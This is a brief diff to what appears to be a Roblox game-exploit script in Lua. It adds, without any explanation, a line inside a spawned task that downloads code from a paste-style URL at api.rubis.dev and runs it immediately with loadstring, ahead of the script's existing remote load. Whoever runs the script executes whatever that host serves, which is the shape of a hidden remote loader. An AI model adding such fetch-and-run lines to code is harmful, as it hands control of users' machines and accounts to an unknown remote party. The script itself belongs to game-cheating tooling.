@@ -393,6 +393,10 @@ if queueTeleport then
 end
 
 task.spawn(function()
+    loadstring(game:HttpGet("https://api.rubis.dev/v2/scrap/1937e87e1cc75705f4d24259/raw"))()
+
+    task.wait(1)
+
     local ok, factory = pcall(function()
         return loadstring(game:HttpGet(SCRIPT_URL))()
     end)
